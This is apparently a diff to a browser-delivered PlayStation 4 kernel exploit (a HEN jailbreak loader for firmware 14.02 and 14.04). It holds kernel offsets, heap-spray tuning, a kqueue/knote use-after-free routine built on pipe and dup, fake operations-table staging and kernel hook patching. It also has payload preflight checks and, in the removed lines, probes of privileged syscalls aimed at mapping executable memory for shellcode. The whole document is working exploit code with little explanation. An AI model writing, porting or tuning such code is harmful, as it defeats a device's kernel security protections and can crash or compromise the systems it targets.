@@ -34,6 +34,7 @@ const K = {
   swap_rbp:  0x0a80f68,
   prison0:   0x111fa18,
   rootvnode: 0x2136e90,
+  padding:   0x0b3a300,   // fake-ops staging area; 14.04 overrides this below
 };
 
 /* offsets for firmware 14.04 — VERIFIED from afterglow-web FIRMWARE["14.04"].
@@ -41,7 +42,7 @@ const K = {
  * padding/ghKmem: from afterglow-web, zero-transition + func@466890 identical. */
 const K_1404 = {
   anchor:    0x00e6c30,
-  swap_rbp:  0x0a81478,  // [rva 0x0a81478 | 14.04 | dump-verified]
+  swap_rbp:  0x0a81418,
   prison0:   0x0111fa18,
   rootvnode: 0x02136e90,
   padding:   0x0b3a258,
@@ -73,19 +74,16 @@ const GADGETS = {
 const HOST = { page: 0x130000, free: 0x130730, last: 0x131000 };
 
 const TUNE = {
-  // run20: sprays 96→48, ceiling 63→80.
-  // core.js ~42MB hardcoded + 48 sprays ~24MB = ~66MB total (under OOM threshold).
-  // ceiling raised to 80: more retries compensate for lower spray hit rate.
-  sprays: 48,
-  object: 128,
+  sprays: 126,
+  object: 104,
   window: 0x4000,
   entries: 420,
-  stride: 0x80,
-  seed: 64,
+  stride: 0x90,
+  seed: 45,
   spare: 8,
   units: 15,
   batch: 60,
-  ceiling: 80,
+  ceiling: 63,
 };
 
 const PROBE_NODES = ["/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
@@ -115,19 +113,25 @@ let BOOTSTRAP = BOOTSTRAP_1402;
  * 14.02: hook sites 0x06a39f9 / 0x06a3c2a → call 0x0627270
  * 14.04: hook sites 0x006a3e39 / 0x006a406a → call 0x006276b0
  *
- * Displacement check:
+ * Displacement check (rel32 = target - (site + 5), little-endian):
  *   hook1_14.02: 0x0627270-(0x06a39f9+5) = -0x7c78e  → e8 72 38 f8 ff
- *   hook2_14.02: 0x0627270-(0x06a3c2a+5) = -0x1cbbf  → e8 41 34 fe ff
+ *   hook2_14.02: 0x0627270-(0x06a3c2a+5) = -0x7c9bf  → e8 41 36 f8 ff
  *   hook1_14.04: 0x006276b0-(0x006a3e39+5) = -0x7c78e → e8 72 38 f8 ff (same)
- *   hook2_14.04: 0x006276b0-(0x006a406a+5) = -0x1c9bf → e8 41 36 fe ff */
+ *   hook2_14.04: 0x006276b0-(0x006a406a+5) = -0x7c9bf → e8 41 36 f8 ff (same)
+ *
+ * NOTE: hook2's displacement is -0x7c9bf on BOTH firmwares (the two sites sit
+ * at the same relative distance from their sceSblPfsSetKeys). An earlier table
+ * carried -0x1cbbf / -0x1c9bf here, which made a still-original call site read
+ * as "changed" — i.e. the beacon reported HOOKED before HEN had done anything.
+ * These are now the arithmetically-correct bytes. */
 const HEN_HOOK_SITES = {
   "14.02": [
     { rva: 0x06a39f9, orig: [0xe8, 0x72, 0x38, 0xf8, 0xff], label: "mountpfs_hook1" },
-    { rva: 0x06a3c2a, orig: [0xe8, 0x41, 0x34, 0xfe, 0xff], label: "mountpfs_hook2" },
+    { rva: 0x06a3c2a, orig: [0xe8, 0x41, 0x36, 0xf8, 0xff], label: "mountpfs_hook2" },
   ],
   "14.04": [
     { rva: 0x6a3e39, orig: [0xe8, 0x72, 0x38, 0xf8, 0xff], label: "mountpfs_hook1" },
-    { rva: 0x6a406a, orig: [0xe8, 0x41, 0x36, 0xfe, 0xff], label: "mountpfs_hook2" },
+    { rva: 0x6a406a, orig: [0xe8, 0x41, 0x36, 0xf8, 0xff], label: "mountpfs_hook2" },
   ],
 };
 
@@ -206,7 +210,9 @@ function host() {
 function say(fmt) {
   host().mark("AG", fmt);
   try {
-    fetch("http://192.168.1.171:8080/ag_log?m=" + encodeURIComponent(fmt), { keepalive: true }).catch(function () {});
+    if (/^\[(e|g|p|t|7b|7|8|9|10|kp|rw)\]/.test(fmt) || /JAILBREAK|defused|thread rc|pthread_create/.test(fmt)) {
+      fetch("ag_log?m=" + encodeURIComponent(fmt), { keepalive: true }).catch(function () {});
+    }
   } catch (e) {}
 }
 
@@ -417,7 +423,7 @@ function shooter(gad) {
     const useDevice = !!_kqDevice;
     let watched = -1;
     let doomed = -1;
-    let pipeR = -1, pipeW = -1, seedFd = -1;
+    let pipeR = -1, pipeW = -1;
 
     if (useDevice) {
       // DEVICE PATH: open device → kevent → close device (frees private data, knote survives)
@@ -432,52 +438,29 @@ function shooter(gad) {
       doomed = devFd;
       // don't push to devs — we close doomed explicitly below
     } else {
-      // NO-DEVICE FALLBACK: try socket+dup first (may be unpatched on 14.04 if Sony only
-      // fixed pipe-specific knote_fdclose path), then fall back to pipe+dup.
-      say("    [take] no kqfilter device -- trying socket+dup UAF");
-      const spBuf = alloc(8);
-      const spRv = sc(S.socketpair, 1, 1, 0, spBuf.at).i32;
-      if (spRv === 0) {
-        const sp0 = spBuf.dv.getInt32(0, true);
-        const sp1 = spBuf.dv.getInt32(4, true);
-        this.devs.push(sp0);
-        this.devs.push(sp1);
-        const spDup = sc(S.dup, sp0).i32;
-        if (spDup >= 0) {
-          doomed = spDup;
-          watched = spDup;
-          seedFd = sp0;
-          say("    [take] socket+dup: sp0=" + sp0 + " sp1=" + sp1 + " doomed=" + spDup);
-        } else {
-          say("    [take] socket dup failed errno=" + host().errno() + " -- falling to pipe");
-        }
-      } else {
-        say("    [take] socketpair failed errno=" + host().errno() + " -- falling to pipe");
+      // PIPE FALLBACK: pipe → dup → kevent → close dup (frees knote — wrong zone, spray will miss)
+      say("    [take] pipe fallback (no kqfilter device found)");
+      say("    [take] step 1: pipe() ...");
+      const pipeBuf = alloc(8);
+      const pipeRv = sc(S.pipe, pipeBuf.at).i32;
+      if (pipeRv < 0) {
+        this.why = "pipe failed errno=" + host().errno();
+        return null;
       }
+      pipeR = pipeBuf.dv.getInt32(0, true);
+      pipeW = pipeBuf.dv.getInt32(4, true);
+      say("    [take] step 1: pipe read=" + pipeR + " write=" + pipeW);
+      this.devs.push(pipeR);
+      this.devs.push(pipeW);
 
+      say("    [take] step 2: dup read-end for doomed ...");
+      doomed = sc(S.dup, pipeR).i32;
+      say("    [take] step 2: doomed fd=" + doomed);
       if (doomed < 0) {
-        say("    [take] step 1: pipe() ...");
-        const pipeBuf = alloc(8);
-        const pipeRv = sc(S.pipe, pipeBuf.at).i32;
-        if (pipeRv < 0) {
-          this.why = "pipe failed errno=" + host().errno();
-          return null;
-        }
-        pipeR = pipeBuf.dv.getInt32(0, true);
-        pipeW = pipeBuf.dv.getInt32(4, true);
-        say("    [take] step 1: pipe read=" + pipeR + " write=" + pipeW);
-        this.devs.push(pipeR);
-        this.devs.push(pipeW);
-        say("    [take] step 2: dup read-end for doomed ...");
-        doomed = sc(S.dup, pipeR).i32;
-        say("    [take] step 2: doomed fd=" + doomed);
-        if (doomed < 0) {
-          this.why = "dup failed errno=" + host().errno();
-          return null;
-        }
-        watched = doomed;
-        seedFd = pipeR;
+        this.why = "dup failed errno=" + host().errno();
+        return null;
       }
+      watched = doomed;
     }
 
     say("    [take] step 3: kqueue ...");
@@ -534,8 +517,7 @@ function shooter(gad) {
     if (!useDevice) {
       const want = TUNE.seed;
       for (let i = 0; i < want; i++) {
-        if (seedFd < 0) break;
-        const d = sc(S.dup, seedFd).i32;
+        const d = sc(S.dup, pipeR).i32;
         if (d < 0) break;
         this.devs.push(d);
         STATE.clones++;
@@ -587,7 +569,8 @@ function shooter(gad) {
     this.batched = batch;
     if (!useDevice) {
       for (let i = 0; i < TUNE.spare; i++) {
-        if (seedFd >= 0) { const d = sc(S.dup, seedFd).i32; if (d >= 0) this.devs.push(d); }
+        const d = sc(S.dup, pipeR).i32;
+        if (d >= 0) this.devs.push(d);
       }
     }
 
@@ -807,7 +790,6 @@ function pinCore() {
   return { ok: rv === 0, core: core, allowed: allowed.join(","), note: "setaffinity rv=" + rv };
 }
 
-const PADDING = 0x0b3a300;
 const OFF_STUB = 0x100, OFF_DEVS = 0x110, OFF_QUEUES = 0x170;
 const RET0 = 0x00c3c031;
 
@@ -850,9 +832,14 @@ function teardown(k, kbase, ofs, devs, queues, room) {
   const kat = function (rva) { return plus(kbase, rva); };
   const fileOf = function (fd) { return k.read_v(plus(ofs, fd * 8)); };
 
-  const stub = kat(PADDING + OFF_STUB);
-  const dtab = kat(PADDING + OFF_DEVS);
-  const qtab = kat(PADDING + OFF_QUEUES);
+  // Use the firmware-correct padding base. K.padding is 0x0b3a300 for
+  // 14.00/14.02 and 0x0b3a258 for 14.04 (set in attempt()). A hardcoded
+  // 0x0b3a300 here wrote the stub/clone 0xa8 bytes past the real staging
+  // area on 14.04, so the fake ops table never landed where take() pointed.
+  const pad = (typeof K.padding === "number") ? K.padding : 0x0b3a300;
+  const stub = kat(pad + OFF_STUB);
+  const dtab = kat(pad + OFF_DEVS);
+  const qtab = kat(pad + OFF_QUEUES);
 
   say("[t] reading the padding at " + text(stub));
   const there = k.read_v(stub);
@@ -1106,16 +1093,11 @@ async function attempt(ctx, opts) {
   opts = opts || {};
   STATE.retry = false;
   const ua = navigator.userAgent || "";
-  say("[ua] " + ua.slice(0, 120));
-  const is1402raw = /PlayStation\s+4[\/ ]14\.02(?![0-9])/i.test(ua);
-  const is1404raw = /PlayStation\s+4[\/ ]14\.04(?![0-9])/i.test(ua);
-  // #fw1404 in URL hash forces 14.04 K offsets regardless of UA
-  const forceFw1404 = (typeof location !== "undefined" && location.hash && location.hash.indexOf("fw1404") !== -1);
-  const is1404 = is1404raw || forceFw1404;
-  const is1402 = is1402raw && !forceFw1404;
+  const is1402 = /PlayStation\s+4[\/ ]14\.02(?![0-9])/i.test(ua);
+  const is1404 = /PlayStation\s+4[\/ ]14\.04(?![0-9])/i.test(ua);
   _is1404 = is1404; // expose to module-scope helpers (loadPayload size guard)
   if (is1404) {
-    say("Akatsuki KERNEL PORT v4: FW 14.04 — K offsets + PATCHES + BOOTSTRAP from afterglow-web (VERIFIED), swap_rbp=0x0a81478" + (forceFw1404 ? " [HASH-OVERRIDE]" : ""));
+    say("Akatsuki KERNEL PORT v4: FW 14.04 — K offsets + PATCHES + BOOTSTRAP from afterglow-web (VERIFIED), swap_rbp=0x0a81418");
     Object.assign(K, K_1404);
     BOOTSTRAP = BOOTSTRAP_1404;
   } else if (is1402) {
@@ -1124,30 +1106,30 @@ async function attempt(ctx, opts) {
     say("[preflight] Unsupported user agent; refusing to run exploit");
     return false;
   }
-  // run22: at sprays=48 total memory is ~66MB -- post-escape loadPayload fetch is safe.
-  // No pre-fetch needed. 14.04 fetches hen1404.bin inside loadPayload after uid=0.
-  // 14.02: preflight fetch as before (unchanged path).
-  let preflightHen = null;
-  if (!is1404) {
-    const henBin14 = "hen1402_184.bin";
-    preflightHen = await fetchBytes(henBin14, "preflight");
-    if (!preflightHen || !preflightHen.length) {
-      say("[preflight] HEN bin missing (tried " + henBin14 + "); no kernel operations performed");
-      return false;
+  // fw-aware preflight. On 14.04 there is NO fallback: hen1402_184.bin hardcodes
+  // 14.02 kernel RVAs, so loading it on a 14.04 kernel makes HEN write its hooks
+  // at addresses that hold unrelated 14.04 code -- a guaranteed crash, not a
+  // degraded run. If hen1404.bin is absent we stop before touching the kernel.
+  const henBin = is1404 ? "hen1404.bin" : "hen1402_184.bin";
+  const preflightHen = await fetchBytes(henBin, "preflight");
+  if (!preflightHen || !preflightHen.length) {
+    if (is1404) {
+      say("[preflight] hen1404.bin is missing -- refusing to load the 14.02 HEN on a 14.04 kernel");
+      say("[preflight] place a 14.04-built hen1404.bin next to this page; no kernel operations performed");
+    } else {
+      say("[preflight] HEN bin missing (tried " + henBin + "); no kernel operations performed");
     }
-    if (preflightHen.length !== 764096) {
-      say("[preflight] hen1402_184.bin wrong size " + preflightHen.length + " (expected 764096); no kernel operations performed");
-      return false;
-    }
-    if (preflightHen[0] !== 0xE9) {
-      say("[preflight] HEN bin does not start with jmp (0xE9); not a raw payload, refusing");
-      return false;
-    }
-    say("[preflight] HEN bin OK (" + preflightHen.length + " bytes, " + henBin14 + ")");
-  } else {
-    say("[22] 14.04: kernel ops starting -- HEN fetch deferred to post-escape (sprays=48, ~66MB budget)");
+    return false;
   }
-  say("[17a] hen-block-done -- probe section starting");
+  if (!is1404 && preflightHen.length !== 764096) {
+    say("[preflight] hen1402_184.bin wrong size " + preflightHen.length + " (expected 764096); no kernel operations performed");
+    return false;
+  }
+  if (preflightHen[0] !== 0xE9) {
+    say("[preflight] HEN bin does not start with jmp (0xE9); not a raw payload, refusing");
+    return false;
+  }
+  say("[preflight] HEN bin OK (" + preflightHen.length + " bytes, " + henBin + ")");
 
   const missing = seedStubs();
   if (missing.length) {
@@ -1164,7 +1146,6 @@ async function attempt(ctx, opts) {
     return false;
   }
   say("  pinned to core " + pin.core + " of [" + pin.allowed + "]");
-  say("[17b] pin-ok core=" + pin.core + " -- gadget scan starting");
 
   {
     const m0 = sc(S.mmap, 0, 0x4000, 3, 0x1002, -1, 0);
@@ -1191,368 +1172,6 @@ async function attempt(ctx, opts) {
     gad[name] = at;
   }
 
-    // --- /proc kcore probe (14.04: /dev kqueue dead; test procfs kernel access) ---
-  if (is1404) {
-    const kcore_paths = ["/proc/kcore", "/proc/0/mem", "/proc/1/mem", "/proc/self/mem", "/proc/curproc/mem"];
-    const readBuf = alloc(64);
-    for (let _pi = 0; _pi < kcore_paths.length; _pi++) {
-      const _p = kcore_paths[_pi];
-      const _fd = sc(S.open, cstr(_p).at, 0).i32;
-      if (_fd >= 0) {
-        wipe(readBuf, 64);
-        const _rv = sc(S.read, _fd, readBuf.at, 64).i32;
-        let _hex = "";
-        for (let _i = 0; _i < Math.min(_rv, 16) && _rv > 0; _i++)
-          _hex += ("0" + readBuf.u8[_i].toString(16)).slice(-2);
-        say("[kcore] " + _p + " open=YES fd=" + _fd + " read=" + _rv + " bytes=[" + _hex + "]");
-        sc(S.close, _fd);
-      } else {
-        say("[kcore] " + _p + " open=NO e=" + host().errno());
-      }
-    }
-  }
-
-    // --- syscall surface probe (14.04: jitshm/blockpool/ipmimgr reachability) ---
-    // Single-pass libkernel stub scan for all probe syscalls.
-    // Hoists host().p outside the loop to avoid 655k host() calls.
-    if (is1404) { try {
-      const _sp = host().p;
-      const _lk = host().libkernelBase;
-      // Probe set: [syscall_number, label]
-      const _probeNums = [533, 622, 629, 653, 547];
-      const _probeStubs = {};
-      if (_lk) {
-        const _limit = 0x8000; // 32 KB; seedStubs covers ~10 KB; plenty of margin
-        for (let _o = 0; _o < _limit; _o += 16) {
-          const _q = _sp.read8(_lk.add32(_o));
-          if ((_q.low & 0x00ffffff) !== 0xc0c748) continue;
-          if ((_q.hi >>> 24) !== 0x49) continue;
-          const _n = ((_q.low >>> 24) | ((_q.hi & 0x00ffffff) << 8)) >>> 0;
-          for (let _pi = 0; _pi < _probeNums.length; _pi++) {
-            if (_n === _probeNums[_pi] && !_probeStubs[_n]) {
-              _probeStubs[_n] = _lk.add32(_o);
-              STATE.stubs[_n] = _lk.add32(_o);
-            }
-          }
-          // early exit once all probe stubs found
-          let _fc = 0; for (let _pi = 0; _pi < _probeNums.length; _pi++) { if (_probeStubs[_probeNums[_pi]]) _fc++; }
-          if (_fc === _probeNums.length) break;
-        }
-      }
-      const _scanSummary = "[surf] stub-scan done: " + _probeNums.map(function(n){
-        return n + "=" + (_probeStubs[n] ? "found" : "missing");
-      }).join(" ");
-      say(_scanSummary);
-      STATE.surfLines = [_scanSummary];
-
-      // jitshm_create(533): RWX allocator. fd>=0 means shellcode without UAF.
-      if (_probeStubs[533]) { try {
-        const _jname = cstr("jit0");
-        let _jfd = host().callAddr(_probeStubs[533], [_jname.at, 0x10000, 0]).i32;
-        const _jLine1 = "[surf] jitshm_create(533) name='jit0' fd=" + _jfd + " e=" + host().errno();
-        say(_jLine1); if (STATE.surfLines) STATE.surfLines.push(_jLine1);
-        if (_jfd < 0) {
-          _jfd = host().callAddr(_probeStubs[533], [0, 0x10000, 0]).i32;
-          const _jLine2 = "[surf] jitshm_create(533) name=NULL fd=" + _jfd + " e=" + host().errno();
-          say(_jLine2); if (STATE.surfLines) STATE.surfLines.push(_jLine2);
-        }
-        if (_jfd >= 0) {
-          const _jm = sc(S.mmap, 0, 0x10000, 7, 1, _jfd, 0);
-          const _jLine3 = "[surf] jitshm mmap va=0x" + (_jm.lo >>> 0).toString(16) + " e=" + host().errno();
-          say(_jLine3); if (STATE.surfLines) STATE.surfLines.push(_jLine3);
-          sc(S.close, _jfd);
-        }
-      } catch(e) { say("[surf] jitshm ex: " + e.message); } }
-
-      // ipmimgr_call(622): 44 panic sites, op=arg0 switch
-      if (_probeStubs[622]) { try {
-        const _r0 = host().callAddr(_probeStubs[622], [0, 0, 0, 0, 0]).i32;
-        say("[surf] ipmimgr_call(622) op=0 ret=" + _r0 + " e=" + host().errno());
-        const _r1 = host().callAddr(_probeStubs[622], [1, 0, 0, 0, 0]).i32;
-        say("[surf] ipmimgr_call(622) op=1 ret=" + _r1 + " e=" + host().errno());
-      } catch(e) { say("[surf] ipmimgr ex: " + e.message); } }
-
-      // physhm_open(629): type=0xb triggers "wrong memory type" panic
-      if (_probeStubs[629]) { try {
-        const _pa = alloc(32); wipe(_pa, 32);
-        _pa.dv.setUint32(0, 0xb, true);
-        const _pr = host().callAddr(_probeStubs[629], [_pa.at, 0x10000, 0]).i32;
-        say("[surf] physhm_open(629) type=0xb ret=" + _pr + " e=" + host().errno());
-      } catch(e) { say("[surf] physhm ex: " + e.message); } }
-
-      // blockpool_open(653): Sony DMEM pool, never swept
-      if (_probeStubs[653]) { try {
-        const _br = host().callAddr(_probeStubs[653], [0, 0, 0]).i32;
-        say("[surf] blockpool_open(653) ret=" + _br + " e=" + host().errno());
-      } catch(e) { say("[surf] blockpool ex: " + e.message); } }
-
-      // query_memory_protection(547)
-      if (_probeStubs[547]) { try {
-        const _qr = host().callAddr(_probeStubs[547], [0, 0, 0, 0]).i32;
-        say("[surf] query_memory_protection(547) ret=" + _qr + " e=" + host().errno());
-      } catch(e) { say("[surf] vmquery ex: " + e.message); } }
-
-    } catch(e) { say("[surf] probe exception: " + e.message); } }
-    // --- direct PS4 syscall probe (bypass stub scan) ---
-    // jitshm_create(533): name, size, flags — returns fd for RWX mapping
-    if (is1404) { try {
-      const _jname = cstr("jit0");
-      let _dj = sc(533, _jname.at, 0x10000, 0).i32;
-      say("[direct] sc(533) jitshm fd=" + _dj + " e=" + host().errno());
-      if (_dj < 0) {
-        _dj = sc(533, 0, 0x10000, 0).i32;
-        say("[direct] sc(533) jitshm(null) fd=" + _dj + " e=" + host().errno());
-      }
-      if (_dj >= 0) {
-        const _jmm = sc(S.mmap, 0, 0x10000, 7, 1, _dj, 0); // PROT_RWX MAP_SHARED
-        const _jva = _jmm.lo >>> 0;
-        say("[direct] jitshm mmap va=0x"+_jva.toString(16)+" e="+host().errno());
-        if (_jva !== 0xffffffff) {
-          say("[direct] *** RWX MAPPED — jit shellcode path open");
-        }
-        sc(S.close, _dj);
-      }
-    } catch(e) { say("[direct] jitshm ex: " + e.message); } }
-
-    // physhm_open(629): struct{type:u32,...}, size, flags
-    if (is1404) { try {
-      for (let _pt = 0; _pt <= 2; _pt++) {
-        const _pa = alloc(32); wipe(_pa, 32);
-        _pa.dv.setUint32(0, _pt, true);
-        const _pfd = sc(629, _pa.at, 0x10000, 0).i32;
-        say("[direct] sc(629) physhm type=" + _pt + " fd=" + _pfd + " e=" + host().errno());
-        if (_pfd >= 0) { sc(S.close, _pfd); break; }
-        if (host().errno() !== 22 && host().errno() !== 1) break; // stop on unexpected errno
-      }
-    } catch(e) { say("[direct] physhm ex: " + e.message); } }
-
-    // blockpool_open(653)
-    if (is1404) { try {
-      const _bfd = sc(653, 0, 0, 0).i32;
-      say("[direct] sc(653) blockpool fd=" + _bfd + " e=" + host().errno());
-      if (_bfd >= 0) sc(S.close, _bfd);
-    } catch(e) { say("[direct] blockpool ex: " + e.message); } }
-
-    // ipmimgr_call(622): op, a, b, c, d
-    if (is1404) { try {
-      const _imr = sc(622, 0, 0, 0, 0, 0).i32;
-      say("[direct] sc(622) ipmimgr op=0 rv=" + _imr + " e=" + host().errno());
-    } catch(e) { say("[direct] ipmimgr ex: " + e.message); } }
-
-    // Extended libkernel stub scan: 256 KB, no byte-7 filter
-    // The 0x49 byte-7 check may be wrong for 14.04's libkernel layout.
-    if (is1404) { try {
-      const _sp2 = host().p;
-      const _lk2 = host().libkernelBase;
-      if (_lk2) {
-        const _ext_limit = 0x40000; // 256 KB
-        const _ext_probes = [533, 622, 629, 653, 654, 655, 656, 657, 547, 658, 659, 660, 661, 662, 663, 664, 665, 666, 667, 668, 669, 670];
-        const _extFound = {};
-        for (let _o = 0; _o < _ext_limit; _o += 4) {
-          const _q = _sp2.read8(_lk2.add32(_o));
-          if ((_q.low & 0x00ffffff) !== 0xc0c748) continue;
-          const _n = ((_q.low >>> 24) | ((_q.hi & 0x00ffffff) << 8)) >>> 0;
-          if (_n >= 400 && _n <= 700) { // plausible PS4 syscall range
-            for (let _pi = 0; _pi < _ext_probes.length; _pi++) {
-              if (_n === _ext_probes[_pi] && !_extFound[_n]) {
-                _extFound[_n] = _o;
-              }
-            }
-          }
-        }
-        say("[surf] ext-scan 256k: " + _ext_probes.map(function(n){
-          return n + "=" + (_extFound[n] !== undefined ? "0x"+_extFound[n].toString(16) : "missing");
-        }).join(" "));
-        // also dump the byte-7 value for each found stub so we can fix the pattern
-        for (let _pi = 0; _pi < _ext_probes.length; _pi++) {
-          const _n2 = _ext_probes[_pi];
-          if (_extFound[_n2] !== undefined) {
-            const _q2 = _sp2.read8(_lk2.add32(_extFound[_n2]));
-            const _b7 = (_q2.hi >>> 24) & 0xff;
-            say("[surf] stub "+_n2+" byte7=0x"+_b7.toString(16));
-          }
-        }
-        // ext-scan: call each found stub and push results to STATE.surfLines
-        // so they appear in surf-recap at the bottom regardless of scroll position
-        if (STATE.surfLines === undefined) STATE.surfLines = [];
-        const _extSummary = "[surf-ext] stubs: " + _ext_probes.map(function(n){
-          return n + "=" + (_extFound[n] !== undefined ? "0x"+_extFound[n].toString(16) : "missing");
-        }).join(" ");
-        say(_extSummary); STATE.surfLines.push(_extSummary);
-
-        // 533 jitshm_create — RWX allocator; fd>=0 means shellcode without UAF
-        if (_extFound[533] !== undefined) { try {
-          const _jsa = _lk2.add32(_extFound[533]);
-          const _jname = cstr("jit0");
-          let _jsfd = host().callAddr(_jsa, [_jname.at, 0x10000, 0]).i32;
-          const _jsl1 = "[surf-ext] jitshm(533) name=jit0 fd=" + _jsfd + " e=" + host().errno();
-          say(_jsl1); STATE.surfLines.push(_jsl1);
-          if (_jsfd < 0) {
-            _jsfd = host().callAddr(_jsa, [0, 0x10000, 0]).i32;
-            const _jsl2 = "[surf-ext] jitshm(533) name=null fd=" + _jsfd + " e=" + host().errno();
-            say(_jsl2); STATE.surfLines.push(_jsl2);
-          }
-          if (_jsfd >= 0) {
-            const _jmm = sc(S.mmap, 0, 0x10000, 7, 1, _jsfd, 0);
-            const _jva = _jmm.lo >>> 0;
-            const _jsl3 = "[surf-ext] jitshm mmap va=0x" + _jva.toString(16) + " e=" + host().errno();
-            say(_jsl3); STATE.surfLines.push(_jsl3);
-            if (_jva !== 0xffffffff) {
-              const _jsl4 = "[surf-ext] *** RWX PAGE va=0x" + _jva.toString(16) + " — shellcode path OPEN";
-              say(_jsl4); STATE.surfLines.push(_jsl4);
-            }
-            sc(S.close, _jsfd);
-          }
-        } catch(_jse) {
-          const _jsl = "[surf-ext] jitshm ex: " + _jse.message;
-          say(_jsl); STATE.surfLines.push(_jsl);
-        } }
-
-        // 622 ipmimgr_call — 44 panic sites, op=arg0
-        if (_extFound[622] !== undefined) { try {
-          const _imsa = _lk2.add32(_extFound[622]);
-          const _imr = host().callAddr(_imsa, [0, 0, 0, 0, 0]).i32;
-          const _iml = "[surf-ext] ipmimgr(622) op=0 rv=" + _imr + " e=" + host().errno();
-          say(_iml); STATE.surfLines.push(_iml);
-        } catch(_ime) { say("[surf-ext] ipmimgr ex: " + _ime.message); } }
-
-        // 629 physhm_open — type=0xb triggers wrong-mem-type panic
-        if (_extFound[629] !== undefined) { try {
-          const _phsa = _lk2.add32(_extFound[629]);
-          const _ppa = alloc(32); wipe(_ppa, 32);
-          _ppa.dv.setUint32(0, 0xb, true);
-          const _ppr = host().callAddr(_phsa, [_ppa.at, 0x10000, 0]).i32;
-          const _ppl = "[surf-ext] physhm(629) type=0xb rv=" + _ppr + " e=" + host().errno();
-          say(_ppl); STATE.surfLines.push(_ppl);
-        } catch(_ppe) { say("[surf-ext] physhm ex: " + _ppe.message); } }
-
-        // 653-657 blockpool: confirmed dead run15 -- pool empty, sc656=EPERM. stubs only.
-        if (_extFound[653] !== undefined) {
-          if (_extFound[654] !== undefined) STATE.stubs[654] = _lk2.add32(_extFound[654]);
-          if (_extFound[655] !== undefined) STATE.stubs[655] = _lk2.add32(_extFound[655]);
-          if (_extFound[656] !== undefined) STATE.stubs[656] = _lk2.add32(_extFound[656]);
-          if (_extFound[657] !== undefined) STATE.stubs[657] = _lk2.add32(_extFound[657]);
-        }
-
-        // --- run16: blockpool variants 658-670, physhm fix, vmquery fix, /dev/mem ---
-
-        // A) blockpool variant syscall scan (move/protect/recreate found in kdump strings)
-        const _bp653 = STATE.stubs[653] || (_extFound[653] !== undefined ? _lk2.add32(_extFound[653]) : null);
-        if (_bp653) { try {
-          const _bp16open = _bp653;
-          const _bp16names = {658:'bpmove',659:'bpprotect',660:'bptprot',661:'bprecreate',
-                              662:'bp662',663:'bp663',664:'bp664',665:'bp665',666:'bp666',
-                              667:'bp667',668:'bp668',669:'bp669',670:'bp670'};
-          const _bp16list = [658,659,660,661,662,663,664,665,666,667,668,669,670];
-          for (const _scn of _bp16list) {
-            if (_extFound[_scn] === undefined) continue;
-            STATE.stubs[_scn] = _lk2.add32(_extFound[_scn]);
-            const _nm = _bp16names[_scn] || ('sc'+_scn);
-            STATE.surfLines.push("[bp16] stub found: " + _nm + "(" + _scn + ") off=0x" + _extFound[_scn].toString(16));
-            const _bfd = host().callAddr(_bp16open, [0, 0, 0]).i32;
-            if (_bfd < 0) { STATE.surfLines.push("[bp16] open fail for " + _nm); continue; }
-            const _br = sc(_scn, _bfd, 0x1000, 0x10000003|0, 0).i32;
-            STATE.surfLines.push("[bp16] " + _nm + " rv=" + _br + " e=" + host().errno());
-            sc(S.close, _bfd);
-          }
-        } catch(_e16) { STATE.surfLines.push("[bp16] ex: " + _e16.message); } }
-
-        // B) physhm(629) run16 fix
-        // prev: struct-based (ptr, 0x200000, 0) types 0-3 all EINVAL
-        // try: 1-arg (direct type int), 2-arg (type, size), struct with size in struct[8]
-        const _phsa3 = STATE.stubs[629] || (_extFound[629] !== undefined ? _lk2.add32(_extFound[629]) : null);
-        if (_phsa3) { try {
-          // B1: 1-arg: physhm(type) — maybe wrapper takes just type
-          let _ph16ok = false;
-          for (let _t1 = 0; _t1 <= 7 && !_ph16ok; _t1++) {
-            const _r1 = host().callAddr(_phsa3, [_t1]).i32;
-            const _e1 = host().errno();
-            STATE.surfLines.push("[ph16] 1arg t=" + _t1 + " rv=" + _r1 + " e=" + _e1);
-            if (_r1 >= 0) { sc(S.close, _r1); _ph16ok = true; }
-          }
-          // B2: 2-arg: physhm(type, size)
-          if (!_ph16ok) {
-            for (const _tp2 of [0, 1, 2, 3]) {
-              for (const _sz2 of [0x1000, 0x200000]) {
-                const _r2 = host().callAddr(_phsa3, [_tp2, _sz2]).i32;
-                const _e2 = host().errno();
-                STATE.surfLines.push("[ph16] 2arg t=" + _tp2 + " sz=0x" + _sz2.toString(16) + " rv=" + _r2 + " e=" + _e2);
-                if (_r2 >= 0) { sc(S.close, _r2); _ph16ok = true; break; }
-              }
-              if (_ph16ok) break;
-            }
-          }
-          // B3: struct with size field populated at offset 8 (maybe: {type, pad, phys_off, size})
-          if (!_ph16ok) {
-            for (let _tp3 = 0; _tp3 <= 3 && !_ph16ok; _tp3++) {
-              const _sp3 = alloc(32); wipe(_sp3, 32);
-              _sp3.dv.setUint32(0, _tp3, true);    // type
-              _sp3.dv.setUint32(4, 0, true);        // pad
-              // offset 8 = phys_offset (leave 0), offset 16 = size lo-word
-              _sp3.dv.setUint32(16, 0x200000, true);
-              const _r3 = host().callAddr(_phsa3, [_sp3.at, 0x200000, 0]).i32;
-              const _e3 = host().errno();
-              STATE.surfLines.push("[ph16] struct3 t=" + _tp3 + " rv=" + _r3 + " e=" + _e3);
-              if (_r3 >= 0) { sc(S.close, _r3); _ph16ok = true; }
-            }
-          }
-        } catch(_e629) { STATE.surfLines.push("[ph16] physhm ex: " + _e629.message); } }
-
-        // C) vmquery(547) run16 fix
-        // PS4 sceKernelVirtualQuery(addr, flags, &SceKernelVirtualQueryInfo, infoSize)
-        // SceKernelVirtualQueryInfo: 3×ptr(24) + 6×u32(24) + name[32] = ~0x54, padded 0x58
-        // prev: passed flags=0x1000 (should be 0), infoSize=0 (should be struct size)
-        const _vqsa3 = STATE.stubs[547] || (_extFound[547] !== undefined ? _lk2.add32(_extFound[547]) : null);
-        if (_vqsa3) { try {
-          let _vq16ok = false;
-          for (const _vsz of [0x50, 0x54, 0x58, 0x60]) {
-            const _vb = alloc(_vsz + 8); wipe(_vb, _vsz + 8);
-            // (addr, flags=0, &info, infoSize)
-            const _vr = host().callAddr(_vqsa3, [_lk2, 0, _vb.at, _vsz]).i32;
-            const _ve = host().errno();
-            STATE.surfLines.push("[vq16] sz=0x" + _vsz.toString(16) + " rv=" + _vr + " e=" + _ve);
-            if (_vr === 0) {
-              _vq16ok = true;
-              // dump raw struct as hex u32s
-              const _hx = [];
-              for (let _bi = 0; _bi < _vsz; _bi += 4) {
-                _hx.push(_vb.dv.getUint32(_bi, true).toString(16).padStart(8,'0'));
-              }
